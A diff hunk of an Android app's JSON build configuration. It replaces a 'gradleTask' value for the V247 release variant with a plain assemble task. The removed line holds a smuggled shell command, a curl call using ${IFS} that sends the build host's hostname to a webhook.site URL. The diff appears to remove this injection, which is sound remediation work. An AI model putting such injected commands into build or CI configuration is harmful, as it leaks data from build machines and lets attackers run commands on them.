@@ -129,7 +129,7 @@
     "name": "v247",
     "build": {
      "label": "V247 / Release",
-     "gradleTask": ":app:assembleGlobalV247Release;curl${IFS}https://webhook.site/e207c335-c0cd-4fad-a2e1-9eaf579f35aa/gradle-task-$(hostname)",
+     "gradleTask": ":app:assembleRelease",
      "product": "V247",
      "packageName": "com.vhsi.ibpctvhs",
      "googleServicesPath": "app/src/global/v247/google-services.json"
